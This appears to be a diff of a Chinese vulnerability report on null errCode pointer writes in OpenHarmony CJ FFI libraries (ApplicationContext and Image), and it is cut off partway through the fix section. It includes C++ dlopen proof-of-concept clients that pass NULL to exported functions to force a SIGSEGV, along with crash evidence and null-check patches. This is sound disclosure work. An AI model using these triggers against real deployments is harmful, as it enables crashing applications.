-`cj_application_context_ffi.cpp` 中 14 个导出入口（`FfiCJApplicationContextOnOnEnvironment`、`OnOnEnvironmentV2`、`OnOnAbilityLifecycle`、`OnOnApplicationStateChange`、`OnOff`、`SetFont`、`SetLanguage`、`SetColorMode`、`GetRunningProcessInformation`、`KillAllProcesses`、`GetCurrentAppCloneIndex`、`RestartApp`、`ClearUpApplicationData`、`SetSupportedProcessCache`）均以 `int32_t *errCode` 作为调用方提供的输出错误码指针。入口先以 `FFI::FFIData::GetData<CJApplicationContext>(id)` 取句柄，当 id 不存在或已释放（context == nullptr）时，错误分支直接写 `*errCode = ERR_ABILITY_RUNTIME_EXTERNAL_INVALID_PARAMETER;`（401），没有任何 `errCode == nullptr` 检查。传未知句柄 id=-1 且 `errCode=NULL` 即在错误处理路径写地址 0，SIGSEGV 落库内。代表性入口 `FfiCJApplicationContextSetColorMode` 于 L167 触发；同文件 16 处写点（含 RestartApp 的 want==nullptr 分支）均同缺判空。v5.1/v6.0 为 13 个函数/15 处写点，v7.0/master 为 14 个函数/16 处写点。
+cj_application_context_ffi.cpp 的 14 个 FfiCJApplicationContext* 导出函数（OnOnEnvironment/OnOnEnvironmentV2/OnOnAbilityLifecycle/OnOnApplicationStateChange/OnOff/SetFont/SetLanguage/SetColorMode/GetRunningProcessInformation/KillAllProcesses/GetCurrentAppCloneIndex/RestartApp/ClearUpApplicationData/SetSupportedProcessCache）均通过 `FFI::FFIData::GetData<CJApplicationContext>(id)` 取句柄；context 为空（未知或已释放 id）时直接写 `*errCode = ERR_ABILITY_RUNTIME_EXTERNAL_INVALID_PARAMETER;`（401），入口未判 errCode 为空。传 errCode=NULL 即在错误处理路径写空地址。v5.1/v6.0 为 13 个函数/15 处写点，v7.0/master 为 14 个函数/16 处写点；master 4ae23f04 仍无判空修复。
 
-**前置条件（如实说明）**：正常 CJ 运行时 errCode 指向栈上 int32 变量，id 来自 `FFI::FFIData::Create`；本条为 FFI 导出边界对输出指针缺少判空的 CWE-476（与 color_cj_null_errptr、bundle_cj_zip_null_errptr 同类但组件与入口族不同），需直接调用导出符号并传 errCode=NULL；无需注册任何 context，纯本地 dlopen 即可触发。影响限于调用进程，按 Medium 5.5 计。
+**触发条件**：调用 FfiCJApplicationContextSetColorMode(-1, 0, nullptr)。对照：id=-1、errCode=&err 时函数正常返回并写入 err=401；FfiCJApplicationContextClearUpApplicationData(-1, &err) 同样返回 err=401，control_exit=0。
 
-**上游状态**：v4.1（84b5ccf4）与 v5.0（537c7c59）无 `cj_application_context_ffi.cpp`（raw 404），not_affected；v5.1（ece6c4ad）、v6.0（67996fa5）、v7.0（af53a61a）、master（4ae23f04）同形且无判空，2026-12-16 复核 master 仍未见修复。
+**影响路径**：FfiCJApplicationContextSetColorMode（L162-171，L167 写 *errCode）；同文件另有 13 个带 int32_t *errCode 的导出入口（共 14 个，16 处写点）
 
 ### 3. PoC 源代码
 
 ```c
-/* 真库 dlopen 驱动（cases/ability_cj_context_null_errptr/poc.c） */
-int32_t err = -12345;
-FfiCJApplicationContextSetColorMode(-1, 0, NULL);       /* cj_application_context_ffi.cpp:167 SEGV */
-/* control */
-FfiCJApplicationContextSetColorMode(-1, 0, &err);       /* returns, err = 401 */
+/* Real-library client for ability_runtime CJ ApplicationContext FFI null errCode deref.
+ *
+ * Target: real libcj_ability_ffi.z.so
+ *   FfiCJApplicationContextSetColorMode(int64_t id, int32_t colorMode, int32_t *errCode)
+ *   FfiCJApplicationContextClearUpApplicationData(int64_t id, int32_t *errCode)
+ *   FfiCJApplicationContextOnOnEnvironment(int64_t id, ..., int32_t *errCode)
+ *
+ * All ApplicationContext FFI wrappers resolve the context via
+ * FFI::FFIData::GetData<CJApplicationContext>(id) and, when the handle is
+ * unknown (context == nullptr), immediately execute
+ *     *errCode = ERR_ABILITY_RUNTIME_EXTERNAL_INVALID_PARAMETER;
+ * without checking errCode for null.  Passing id = -1 and errCode = nullptr
+ * writes to address 0 -> SIGSEGV.
+ *
+ *   ./client <lib> control  -> unknown id, valid &err, returns normally with err set
+ *   ./client <lib> trigger  -> unknown id, errCode=nullptr
+ */
+#include <dlfcn.h>
+#include <cstdint>
+#include <cstdio>
+#include <cstring>
+
+using SetColorModeFn = void (*)(int64_t, int32_t, int32_t *);
+using ClearDataFn = void (*)(int64_t, int32_t *);
+
+int main(int argc, char **argv)
+{
+    if (argc < 3) {
+        fprintf(stderr, "usage: %s <lib> <control|trigger>\n", argv[0]);
+        return 2;
+    }
+    const bool control = (strcmp(argv[2], "control") == 0);
+    void *h = dlopen(argv[1], RTLD_NOW | RTLD_LOCAL);
+    if (h == nullptr) {
+        fprintf(stderr, "[run] dlopen failed: %s\n", dlerror());
+        return 2;
+    }
+    auto setColorMode = reinterpret_cast<SetColorModeFn>(
+        dlsym(h, "FfiCJApplicationContextSetColorMode"));
+    auto clearData = reinterpret_cast<ClearDataFn>(
+        dlsym(h, "FfiCJApplicationContextClearUpApplicationData"));
+    if (setColorMode == nullptr || clearData == nullptr) {
+        fprintf(stderr, "[run] dlsym failed: %s\n", dlerror());
+        return 2;
+    }
+    int32_t err = -12345;
+    int32_t *errPtr = control ? &err : nullptr;
+    fprintf(stderr, "[run] %s FfiCJApplicationContextSetColorMode(id=-1, colorMode=0, errCode=%p)\n",
+        control ? "control" : "trigger", static_cast<void *>(errPtr));
+    fflush(stderr);
+    setColorMode(-1, 0, errPtr);
+    fprintf(stderr, "[run] returned err=%d\n", err);
+    fflush(stderr);
+    if (control) {
+        err = -12345;
+        fprintf(stderr, "[run] control FfiCJApplicationContextClearUpApplicationData(id=-1, errCode=%p)\n",
+            static_cast<void *>(&err));
+        fflush(stderr);
+        clearData(-1, &err);
+        fprintf(stderr, "[run] returned err=%d\n", err);
+        fflush(stderr);
+    }
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/ability_cj_context_null_errptr/poc.c`；脚本 `tools/harness/repro/ability_cj_context_null_errptr/run.sh`。
-
-**运行结果（2026-12-16，真库 libcj_ability_ffi.z.so）**：
-
-```
-trigger: [run] trigger FfiCJApplicationContextSetColorMode(id=-1, colorMode=0, errCode=0)
-         (SIGSEGV) trigger_exit=139
-         gdb: pc 0x7fffec8664c1 -> libcj_ability_ffi.z.so file offset 0x264c1
-         llvm-addr2line(lib.unstripped)：FfiCJApplicationContextSetColorMode.cfi
-             cj_application_context_ffi.cpp:167
-         反汇编 264c1: movl $401,(%r14)
-control: [run] control FfiCJApplicationContextSetColorMode(id=-1, colorMode=0, errCode=0x...)
-         [run] returned err=401
-         [run] control FfiCJApplicationContextClearUpApplicationData(id=-1, errCode=0x...)
-         [run] returned err=401，control_exit=0
-```
-
-**层级为「真库」**：直接驱动随树产出的 `out/x86_64_virt/ability/ability_runtime/libcj_ability_ffi.z.so`，客户端仅用树内 clang + musl sysroot 编译。证据：`tools/harness/repro/ability_cj_context_null_errptr/evidence/{trigger,control,gdb_trigger}.log` 与 `symbolize.txt`。
+**PoC 使用方法**：
+['bash tools/harness/repro/ability_cj_context_null_errptr/run.sh      # 真库 trigger SIGSEGV exit 139; control exit 0', 'bash tools/harness/repro/ability_cj_context_null_errptr/run_gdb.sh  # gdb：libcj_ability_ffi 0x264c1 = cj_application_context_ffi.cpp:167']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/ability/ability_runtime` 的 `libcj_ability_ffi.z.so`（CJ ApplicationContext FFI）。
-- **影响功能**：14 个带 `int32_t *errCode` 的 `FfiCJApplicationContext*` 导出入口（错误路径写 *errCode）。
-- **影响版本**：v5.1（ece6c4ad）、v6.0（67996fa5）、v7.0（af53a61a）、master（4ae23f04）affected；v4.1/v5.0 无该文件 → not_affected。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（5.5）。确定的空指针写（真库 SIGSEGV），影响限于调用进程。
+**影响的代码模块**：foundation/ability/ability_runtime
+
+**影响的功能模块**：foundation/ability/ability_runtime · frameworks/cj/ffi
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 4ae23f04b8f4 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 4 = 运行实证 1 + 符号探测 3；not_affected 2；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-在 14 个带 `int32_t *errCode` 的入口首行判空 errCode 并立即返回（void 返回、int32_t 返回 -1、`CArrProcessInformation` 返回 `{}`；补丁 `cases/ability_cj_context_null_errptr/patch.diff`，镜像 `patches/ability_cj_context_null_errptr.patch`）：
+在 14 个带 `int32_t *errCode` 的 FfiCJApplicationContext* 入口首行增加 `if (errCode == nullptr) { TAG_LOGE(AAFwkTag::CONTEXT, "null errCode"); return <-1 / {} / 空>; }`，再执行 GetData 与错误分支；补丁见 cases/ability_cj_context_null_errptr/patch.diff（镜像 patches/ability_cj_context_null_errptr.patch，覆盖 14 个函数）。
 
-```cpp
-if (errCode == nullptr) {
-    TAG_LOGE(AAFwkTag::CONTEXT, "null errCode");
-    return;  /* 或 -1 / {} */
-}
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/ability/ability_runtime/frameworks/cj/ffi/cj_application_context_ffi.cpp
++++ b/foundation/ability/ability_runtime/frameworks/cj/ffi/cj_application_context_ffi.cpp
+@@ -63,6 +63,10 @@
+ int32_t FfiCJApplicationContextOnOnEnvironment(int64_t id, void (*cfgCallback)(CConfiguration),
+                                                void (*memCallback)(int32_t), int32_t *errCode)
+ {
++    if (errCode == nullptr) {
++        TAG_LOGE(AAFwkTag::CONTEXT, "null errCode");
++        return -1;
++    }
+     auto context = FFI::FFIData::GetData<CJApplicationContext>(id);
+     if (context == nullptr) {
+         TAG_LOGE(AAFwkTag::CONTEXT, "null context");
+@@ -75,6 +79,10 @@
+ int32_t FfiCJApplicationContextOnOnEnvironmentV2(int64_t id, void (*cfgCallback)(CConfigurationV2),
+                                                  void (*memCallback)(int32_t), int32_t *errCode)
+ {
++    if (errCode == nullptr) {
++        TAG_LOGE(AAFwkTag::CONTEXT, "null errCode");
++        return -1;
++    }
+     auto context = FFI::FFIData::GetData<CJApplicationContext>(id);
+     if (context == nullptr) {
+         TAG_LOGE(AAFwkTag::CONTEXT, "null context");
+@@ -86,6 +94,10 @@
+ 
+ int32_t FfiCJApplicationContextOnOnAbilityLifecycle(int64_t id, CArrI64 cFuncIds, int32_t *errCode)
+ {
++    if (errCode == nullptr) {
++        TAG_LOGE(AAFwkTag::CONTEXT, "null errCode");
++        return -1;
++    }
+     auto context = FFI::FFIData::GetData<CJApplicationContext>(id);
+     if (context == nullptr) {
+         TAG_LOGE(AAFwkTag::CONTEXT, "null context");
+@@ -103,6 +115,10 @@
+ int32_t FfiCJApplicationContextOnOnApplicationStateChange(int64_t id, void (*foregroundCallback)(void),
+                                                           void (*backgroundCallback)(void), int32_t *errCode)
+ {
++    if (errCode == nullptr) {
++        TAG_LOGE(AAFwkTag::CONTEXT, "null errCode");
++        return -1;
++    }
+     auto context = FFI::FFIData::GetData<CJApplicationContext>(id);
+     if (context == nullptr) {
+         TAG_LOGE(AAFwkTag::CONTEXT, "null context");
+@@ -114,6 +130,10 @@
+ 
+ void FfiCJApplicationContextOnOff(int64_t id, const char *type, int32_t callbackId, int32_t *errCode)
+ {
++    if (errCode == nullptr) {
++        TAG_LOGE(AAFwkTag::CONTEXT, "null errCode");
++        return;
++    }
+     auto context = FFI::FFIData::GetData<CJApplicationContext>(id);
+     if (context == nullptr) {
+         TAG_LOGE(AAFwkTag::CONTEXT, "null context");
+@@ -137,6 +157,10 @@
+ 
+ void FfiCJApplicationContextSetFont(int64_t id, const char *font, int32_t *errCode)
+ {
++    if (errCode == nullptr) {
++        TAG_LOGE(AAFwkTag::CONTEXT, "null errCode");
++        return;
++    }
+     auto context = FFI::FFIData::GetData<CJApplicationContext>(id);
+     if (context == nullptr) {
+         TAG_LOGE(AAFwkTag::CONTEXT, "null context");
+@@ -149,6 +173,10 @@
+ 
+ void FfiCJApplicationContextSetLanguage(int64_t id, const char *language, int32_t *errCode)
+ {
++    if (errCode == nullptr) {
++        TAG_LOGE(AAFwkTag::CONTEXT, "null errCode");
++        return;
++    }
+     auto context = FFI::FFIData::GetData<CJApplicationContext>(id);
+     if (context == nullptr) {
+         TAG_LOGE(AAFwkTag::CONTEXT, "null context");
+@@ -161,6 +189,10 @@
+ 
+ void FfiCJApplicationContextSetColorMode(int64_t id, int32_t colorMode, int32_t *errCode)
+ {
++    if (errCode == nullptr) {
++        TAG_LOGE(AAFwkTag::CONTEXT, "null errCode");
++        return;
++    }
+     auto context = FFI::FFIData::GetData<CJApplicationContext>(id);
+     if (context == nullptr) {
+         TAG_LOGE(AAFwkTag::CONTEXT, "null context");
+@@ -198,6 +230,10 @@
+ 
+ CArrProcessInformation FfiCJApplicationContextGetRunningProcessInformation(int64_t id, int32_t *errCode)
+ {
++    if (errCode == nullptr) {
++        TAG_LOGE(AAFwkTag::CONTEXT, "null errCode");
++        return {};
++    }
+     CArrProcessInformation cArrProcessInformation = {.head = nullptr, .size = 0};
+     auto context = FFI::FFIData::GetData<CJApplicationContext>(id);
+     if (context == nullptr) {
+@@ -231,6 +267,10 @@
+ 
+ void FfiCJApplicationContextKillAllProcesses(int64_t id, bool clearPageStack, int32_t *errCode)
+ {
++    if (errCode == nullptr) {
++        TAG_LOGE(AAFwkTag::CONTEXT, "null errCode");
++        return;
++    }
+     auto context = FFI::FFIData::GetData<CJApplicationContext>(id);
+     if (context == nullptr) {
+         TAG_LOGE(AAFwkTag::CONTEXT, "null context");
+@@ -242,6 +282,10 @@
+ 
+ int32_t FfiCJApplicationContextGetCurrentAppCloneIndex(int64_t id, int32_t *errCode)
+ {
++    if (errCode == nullptr) {
++        TAG_LOGE(AAFwkTag::CONTEXT, "null errCode");
++        return -1;
++    }
+     auto context = FFI::FFIData::GetData<CJApplicationContext>(id);
+     if (context == nullptr) {
+         TAG_LOGE(AAFwkTag::CONTEXT, "null context");
+@@ -253,6 +297,10 @@
+ 
+ void FfiCJApplicationContextRestartApp(int64_t id, WantHandle want, int32_t *errCode)
+ {
++    if (errCode == nullptr) {
++        TAG_LOGE(AAFwkTag::CONTEXT, "null errCode");
++        return;
++    }
+     auto context = FFI::FFIData::GetData<CJApplicationContext>(id);
+     if (context == nullptr) {
+         TAG_LOGE(AAFwkTag::CONTEXT, "null context");
+@@ -270,6 +318,10 @@
+ 
+ void FfiCJApplicationContextClearUpApplicationData(int64_t id, int32_t *errCode)
+ {
++    if (errCode == nullptr) {
++        TAG_LOGE(AAFwkTag::CONTEXT, "null errCode");
++        return;
++    }
+     auto context = FFI::FFIData::GetData<CJApplicationContext>(id);
+     if (context == nullptr) {
+         TAG_LOGE(AAFwkTag::CONTEXT, "null context");
+@@ -281,6 +333,10 @@
+ 
+ void FfiCJApplicationContextSetSupportedProcessCache(int64_t id, bool isSupported, int32_t *errCode)
+ {
++    if (errCode == nullptr) {
++        TAG_LOGE(AAFwkTag::CONTEXT, "null errCode");
++        return;
++    }
+     auto context = FFI::FFIData::GetData<CJApplicationContext>(id);
+     if (context == nullptr) {
+         TAG_LOGE(AAFwkTag::CONTEXT, "null context");
+
 ```
 
 ---
-
 
 ## image-cj-null-errptr
 
@@ -7291,88 +12751,385 @@ if (errCode == nullptr) {
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/multimedia/image_framework（CJ Image FFI 库 libcj_image_ffi.z.so） |
-| 源码文件 | frameworks/kits/cj/src/image_ffi.cpp（调用链至 frameworks/innerkitsimpl/codec/src/image_source.cpp） |
-| 关键行号 | `FfiOHOSCreateImageSourceByPath` image_ffi.cpp:46-70（L50 `ImageSourceImpl::CreateImageSource(path, *errCode)`、L51 解引用）；崩溃点 image_source.cpp:380 `errorCode = ERR_IMAGE_SOURCE_DATA;`；同文件 20 个带 `uint32_t* errCode/errorCode` 的导出入口、51 处 `*errCode` + 23 处 `*errorCode` |
-| CVE 编号 | （新发现；master 08b939bc 仍无修复） |
-| CWE 分类 | CWE-476（空指针解引用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | 20 个 ImageSource/ImageCreator/Picture/Metadata CJ FFI 入口未判 errCode 为空即解引用/传引用；传 errCode=NULL 时于 image_source.cpp:380 写地址 0 SIGSEGV（真库 run_exit=139，反汇编 `movl $62980110,(%r15)`）；影响限调用进程 |
+| 组件 | foundation/multimedia/image_framework |
+| 源码文件 | foundation/multimedia/image_framework/frameworks/kits/cj/src/image_ffi.cpp:46-70（FfiOHOSCreateImageSourceByPath：L50 `ImageSourceImpl::CreateImageSource(path, *errCode)`，L51 解引用） |
+| 关键行号 | [46, 70] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-476 |
 
-```cpp
-// image_ffi.cpp（本地修复前形态，L46-52）
+> 源码片段（`foundation/multimedia/image_framework/frameworks/kits/cj/src/image_ffi.cpp:46-70（FfiOHOSCreateImageSourceByPath：L50 `ImageSourceImpl::CreateImageSource(path, *errCode)`，L51 解引用）` 关键行号 [46, 70]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    }
+    return path;
+}
+
 FFI_EXPORT int64_t FfiOHOSCreateImageSourceByPath(char* uri, uint32_t* errCode)
 {
     IMAGE_LOGD("[ImageSource] FfiOHOSCreateImageSourceByPath start");
     std::string path = FileUrlToRawPath(uri);
     std::unique_ptr<ImageSource> ptr_ = ImageSourceImpl::CreateImageSource(path, *errCode);
     if (*errCode != SUCCESS_CODE) {
+        IMAGE_LOGE("[ImageSource] FfiOHOSCreateImageSourceByPath failed");
         return INIT_FAILED;
     }
-    ...
+    auto nativeImage = FFIData::Create<ImageSourceImpl>(move(ptr_));
+    if (!nativeImage) {
+        IMAGE_LOGE("[ImageSource] FfiOHOSCreateImageSourceByPath failed");
+        *errCode = ERR_IMAGE_INIT_ABNORMAL;
+        return INIT_FAILED;
+    }
+    nativeImage->SetPathName(path);
+    IMAGE_LOGD("[ImageSource] FfiOHOSCreateImageSourceByPath success");
+    return nativeImage->GetID();
 }
-// image_source.cpp:378-381
-ImageSource::DoImageSourceCreate(..., uint32_t &errorCode, ...)
+
+static SourceOptions ParseCSourceOptions(CSourceOptions opts)
 {
-    errorCode = ERR_IMAGE_SOURCE_DATA;   // L380 写空引用
+    SourceOptions options;
+    options.baseDensity = opts.baseDensity;
+    options.pixelFormat = PixelFormat(opts.pixelFormat);
+    options.size.height = opts.height;
+    options.size.width = opts.width;
+    IMAGE_LOGD("[ImageSource] SourceOptions height is %{public}d, width is %{public}d", options.size.height,
+        options.size.width);
+
 ```
 
 ### 2. 漏洞详细描述
 
-`image_ffi.cpp` 中 20 个导出的 CJ FFI 入口接收 `uint32_t *errCode`（部分命名 `errorCode`）作为输出错误码指针，但没有任何入口检查 `errCode == nullptr`。代表性入口 `FfiOHOSCreateImageSourceByPath` 把 `*errCode` 作为 `uint32_t&` 传给 `ImageSourceImpl::CreateImageSource`，再进入 `ImageSource::CreateImageSource` → `ImageSource::DoImageSourceCreate(..., uint32_t &errorCode, ...)`；`DoImageSourceCreate` 在 L380 立即写 `errorCode = ERR_IMAGE_SOURCE_DATA;`（0x03C1000E = 62980110）。当调用方传 `errCode=NULL` 时，引用绑定到地址 0，写操作在该函数内触发 SIGSEGV（崩溃 PC 位于 `libimage_native.z.so`，调用来自 `libcj_image_ffi.z.so`）。v5.0/v5.1/v6.0 分支入口向 `CreateImageSource` 传 errCode 指针并在返回后立刻执行 `if (*errCode != SUCCESS_CODE)`，同样在空指针上解引用。其余 19 个入口（ImageSource/ImageCreator/Picture/Metadata 系列）同缺判空。
+image_ffi.cpp 中 20 个 CJ FFI 导出入口（FfiOHOSCreateImageSourceByPath/PathWithOption/ByFd/ByFdWithOption/ByBuffer/ByBufferWithOption/ByRawFile、FfiOHOSCreateIncrementalSource、FfiOHOSImageSourceGetImageInfo/V2、FfiOHOSGetSupportedFormats、FfiOHOSGetImageProperty、FfiOHOSImageSourceCreatePixelMapList/V2、FfiOHOSImageSourceGetDelayTime、FfiImageImageSourceImplGetDisposalTypeList、FFiOHOSImageCreatorDequeueImage、FfiImagePictureImplCreatePicture、FfiImagePictureImplGetMetadata、FfiImageMetadataImplGetAllProperties）均接收 uint32_t* errCode（或 errorCode）输出指针且不判空。以 FfiOHOSCreateImageSourceByPath 为例，L49-50 将路径与 `*errCode` 传入 `ImageSourceImpl::CreateImageSource(const std::string&, uint32_t&)`，内部进入 `ImageSource::DoImageSourceCreate(..., uint32_t &errorCode, ...)`，在 image_source.cpp:380 先写 `errorCode = ERR_IMAGE_SOURCE_DATA;`（62980110/0x03C1000E）；errCode 为 NULL 时该引用绑定空地址，写操作 SIGSEGV。v5.0-6.0 入口向 CreateImageSource 传 errCode 指针并在返回后立即 `if (*errCode != SUCCESS_CODE)`，同样空指针解引用。master 08b939bc 仍未判空。
 
-**前置条件（如实说明）**：正常 CJ 运行时 errCode 指向栈上 uint32 变量；本条为 FFI 导出边界对输出指针缺少判空的 CWE-476（与 color/bundle/ability 的 errCode 族同类，但属于 image_framework CJ 图像 FFI 的另一组入口），需直接调用导出符号并传 errCode=NULL；无需有效图片文件、服务或上下文，纯本地 dlopen 即可触发。影响限于调用进程，按 Medium 5.5 计。
+**触发条件**：调用 FfiOHOSCreateImageSourceByPath("/nonexistent-img", nullptr)。对照：errCode 指向有效 uint32_t 时返回 id=-1、err=62980110；FfiOHOSCreateImageSourceByFd(-1, &err) 同返回 id=-1、err=62980110，control_exit=0。
 
-**上游状态**：v4.1（dffe7298）无 `image_ffi.cpp`（raw 404）→ not_affected；v5.0（b7622e00）L60、v5.1（3d19879d）L63、v6.0（bb307c2d）L50、v7.0（a495bcfa）L50、master（08b939bc）L50-51 均为同一无判空形态，2026-12-16 复核 master 仍未见修复。
+**影响路径**：FfiOHOSCreateImageSourceByPath（image_ffi.cpp:46-70）；同文件 20 个带 uint32_t* errCode/errorCode 的导出入口（51 处 *errCode + 23 处 *errorCode）
 
 ### 3. PoC 源代码
 
 ```c
-/* 真库 dlopen 驱动（cases/image_cj_null_errptr/poc.c） */
-int64_t ret = FfiOHOSCreateImageSourceByPath("/nonexistent-img", NULL);
-/* control */
-uint32_t err = 0; FfiOHOSCreateImageSourceByPath("/nonexistent-img", &err); // id=-1, err=62980110
+/* Real-library client for image_framework CJ FFI null errCode deref.
+ *
+ * Target: real libcj_image_ffi.z.so
+ *   FfiOHOSCreateImageSourceByPath(char* uri, uint32_t* errCode)
+ *   FfiOHOSCreateImageSourceByFd(int fd, uint32_t* errCode)
+ *
+ * ImageSource/ImagePacker CJ FFI wrappers pass `*errCode` straight into the
+ * native ImageSource::Create* call and then test `*errCode != SUCCESS_CODE`
+ * without checking errCode for null.  Passing errCode=nullptr dereferences
+ * address 0 in the exported wrapper.
+ *
+ *   ./client <lib> control  -> invalid path, valid &err, returns INIT_FAILED with err set
+ *   ./client <lib> trigger  -> invalid path, errCode=nullptr
+ */
+#include <dlfcn.h>
+#include <cstdint>
+#include <cstdio>
+#include <cstring>
+
+using CreateByPathFn = int64_t (*)(char *, uint32_t *);
+using CreateByFdFn = int64_t (*)(int32_t, uint32_t *);
+
+int main(int argc, char **argv)
+{
+    if (argc < 3) {
+        fprintf(stderr, "usage: %s <lib> <control|trigger>\n", argv[0]);
+        return 2;
+    }
+    const bool control = (strcmp(argv[2], "control") == 0);
+    void *h = dlopen(argv[1], RTLD_NOW | RTLD_LOCAL);
+    if (h == nullptr) {
+        fprintf(stderr, "[run] dlopen failed: %s\n", dlerror());
+        return 2;
+    }
+    auto byPath = reinterpret_cast<CreateByPathFn>(dlsym(h, "FfiOHOSCreateImageSourceByPath"));
+    auto byFd = reinterpret_cast<CreateByFdFn>(dlsym(h, "FfiOHOSCreateImageSourceByFd"));
+    if (byPath == nullptr || byFd == nullptr) {
+        fprintf(stderr, "[run] dlsym failed: %s\n", dlerror());
+        return 2;
+    }
+    uint32_t err = 0xdeadbeefu;
+    uint32_t *errPtr = control ? &err : nullptr;
+    fprintf(stderr, "[run] %s FfiOHOSCreateImageSourceByPath(uri=\"/nonexistent-img\", errCode=%p)\n",
+        control ? "control" : "trigger", static_cast<void *>(errPtr));
+    fflush(stderr);
+    int64_t ret = byPath(const_cast<char *>("/nonexistent-img"), errPtr);
+    fprintf(stderr, "[run] returned id=%lld err=%u\n", static_cast<long long>(ret), err);
+    fflush(stderr);
+    if (control) {
+        err = 0xdeadbeefu;
+        fprintf(stderr, "[run] control FfiOHOSCreateImageSourceByFd(fd=-1, errCode=%p)\n",
+            static_cast<void *>(&err));
+        fflush(stderr);
+        ret = byFd(-1, &err);
+        fprintf(stderr, "[run] returned id=%lld err=%u\n", static_cast<long long>(ret), err);
+        fflush(stderr);
+    }
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/image_cj_null_errptr/poc.c`；脚本 `tools/harness/repro/image_cj_null_errptr/run.sh`。
-
-**运行结果（2026-12-16，真库 libcj_image_ffi.z.so）**：
-
-```
-trigger: [run] trigger FfiOHOSCreateImageSourceByPath(uri="/nonexistent-img", errCode=0)
-         (SIGSEGV) trigger_exit=139
-         gdb: pc 0x7fffefb1610c -> libimage_native.z.so file offset 0xd610c
-         llvm-addr2line(lib.unstripped)：ImageSource::DoImageSourceCreate
-             image_source.cpp:380 (errorCode = ERR_IMAGE_SOURCE_DATA)
-         反汇编 0xd610c: movl $62980110,(%r15)
-control: [run] control FfiOHOSCreateImageSourceByPath(... errCode=0x...)
-         [run] returned id=-1 err=62980110
-         [run] control FfiOHOSCreateImageSourceByFd(fd=-1, errCode=0x...)
-         [run] returned id=-1 err=62980110，control_exit=0
-```
-
-**层级为「真库」**：直接驱动随树产出的 `out/x86_64_virt/multimedia/image_framework/libcj_image_ffi.z.so`（及其依赖 `libimage_native.z.so`），客户端仅用树内 clang + musl sysroot 编译。证据：`tools/harness/repro/image_cj_null_errptr/evidence/{trigger,control,gdb_trigger}.log` 与 `symbolize.txt`。
+**PoC 使用方法**：
+['bash tools/harness/repro/image_cj_null_errptr/run.sh      # 真库 trigger SIGSEGV exit 139; control exit 0', 'bash tools/harness/repro/image_cj_null_errptr/run_gdb.sh  # gdb：libimage_native 0xd610c = image_source.cpp:380']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/multimedia/image_framework` 的 `libcj_image_ffi.z.so`（CJ ImageSource/ImageCreator/Picture/Metadata FFI）。
-- **影响功能**：20 个带 `uint32_t *errCode/errorCode` 的导出入口（ImageSource 创建、GetImageInfo/GetProperty/GetSupportedFormats、CreatePixelMapList、图片 Metadata/Picture 等）。
-- **影响版本**：v5.0（b7622e00）、v5.1（3d19879d）、v6.0（bb307c2d）、v7.0（a495bcfa）、master（08b939bc）affected；v4.1 无该文件 → not_affected。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（5.5）。确定的空指针写（真库 SIGSEGV），影响限于调用进程。
+**影响的代码模块**：foundation/multimedia/image_framework
+
+**影响的功能模块**：foundation/multimedia/image_framework · frameworks/kits/cj/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 08b939bce6fc 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 5 = 运行实证 1 + 符号探测 4；not_affected 1；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-在 20 个带 `uint32_t* errCode/errorCode` 的入口首行判空并返回默认值（int64_t 返回 `INIT_FAILED`，uint32_t 返回 `ERR_IMAGE_INIT_ABNORMAL`，`char*` 返回 `nullptr`，聚合结构返回 `{}`；补丁 `cases/image_cj_null_errptr/patch.diff`，镜像 `patches/image_cj_null_errptr.patch`）：
+在 20 个带 `uint32_t* errCode` / `errorCode` 的 image_ffi.cpp 导出入口首行增加判空并返回默认值（int64_t 返回 INIT_FAILED，uint32_t 返回 ERR_IMAGE_INIT_ABNORMAL，char* 返回 nullptr，结构体返回 {}）；补丁见 cases/image_cj_null_errptr/patch.diff（镜像 patches/image_cj_null_errptr.patch，覆盖 20 个函数）。
 
-```cpp
-if (errCode == nullptr) {
